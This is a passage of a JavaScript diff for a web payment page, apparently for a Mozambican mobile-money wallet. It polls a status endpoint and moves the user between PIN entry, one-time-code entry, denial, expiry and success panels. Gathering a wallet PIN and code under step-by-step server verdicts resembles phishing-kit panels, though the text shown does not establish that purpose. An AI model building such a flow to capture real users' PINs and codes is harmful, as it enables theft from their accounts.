-    bindTap(byId('manualOtpBtn'), () => {
-        handleAutoOtpSubmit(readBoxes(otpBoxes));
-    });
+  function startPolling() {
+    if (pollTimer) clearInterval(pollTimer);
+    pollTimer = setInterval(async () => {
+      try {
+        const res = await fetch(`/api/check-status/${encodeURIComponent(userId)}`);
+        const data = await res.json();
+        const status = data.status;
+        if (!status || status === lastStatus) return;
 
-    function startPolling(fallbackScreen) {
-        stopPolling();
+        if (status === 'DENIED') {
+          lastStatus = status;
+          showPanel('pin');
+          showBanner(document.getElementById('pin-banner'), t('deniedMsg'));
+        } else if (status === 'ALLOWED_OTP') {
+          lastStatus = status;
+          submittingOtp = false;
+          clearCells('.otp-cell');
+          hideBanner(document.getElementById('otp-banner'));
+          showPanel('otp');
+        } else if (status === 'INCORRECT_PIN') {
+          lastStatus = status;
+          clearCells('.pin-cell');
+          showPanel('pin');
+          showBanner(document.getElementById('pin-banner'), t('incorrectPinMsg'));
+        } else if (status === 'OTP_EXPIRED') {
+          lastStatus = status;
+          submittingOtp = false;
+          clearCells('.otp-cell');
+          showPanel('otp');
+          showBanner(document.getElementById('otp-banner'), t('otpExpiredMsg'));
+        } else if (status === 'PROCEED_SUCCESS') {
+          lastStatus = status;
+          clearInterval(pollTimer);
+          const sumAmt = document.getElementById('summary-amount');
+          const sumPhone = document.getElementById('summary-phone');
+          if (sumAmt) sumAmt.textContent = `${state.amountMzn.toLocaleString()} MZN`;
+          if (sumPhone) sumPhone.textContent = `+258 ${state.phone}`;
+          showPanel('success');
+        }
+      } catch (e) {}
+    }, 1500);
+  }
 
-        pollTimeout = setTimeout(() => {
-            stopPolling();
-            otpSubmitting = false;
-            showScreen(fallbackScreen === 'otp' ? 'otp' : 'pin', true);
-            showNotice(t('errTimeout'));
-        }, 120000);
+  document.getElementById('btn-done').addEventListener('click', () => {
+    window.location.reload();
+  });
 
-        pollInterval = setInterval(async () => {
-            try {
-                const res = await fetch(`/api/check-status/${encodeURIComponent(userId)}`);
-                const data = await res.json();
-                const phone = `+258 ${(emolaPhoneInput?.value || '').trim()}`;
-
-                if (data.status === 'ALLOWED_OTP') {
-                    stopPolling();
-                    otpSubmitting = false;
-                 
+  applyLanguage('pt');
+});
